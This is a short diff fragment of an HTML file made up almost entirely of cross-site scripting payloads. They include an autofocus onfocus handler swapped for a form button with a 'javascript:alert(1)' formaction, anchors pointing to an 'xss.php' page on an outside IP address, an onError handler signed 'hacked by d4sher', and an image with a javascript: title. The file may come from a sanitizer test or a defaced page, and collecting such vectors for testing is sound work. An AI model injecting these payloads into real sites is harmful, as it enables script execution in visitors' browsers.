@@ -4,6 +4,6 @@
 [mi link](https://187.162.217.94/xss.php)
 <</p>
 </div><div>>
-<input type="text" id="search-text" name="query" value="" onfocus="alert(1)" autofocus="" />
+<form id="test"></form><button form="test" formaction="javascript:alert(1)">X</button>
 <A HREF="https://187.162.217.94/xss.php" onError="alert(hacked by d4sher)">XSS</A>
 <img src="https://i.ytimg.com/vi/BQCFKh-i33c/maxresdefault.jpg" alt="injected" title="javascript:alert('XSS');">
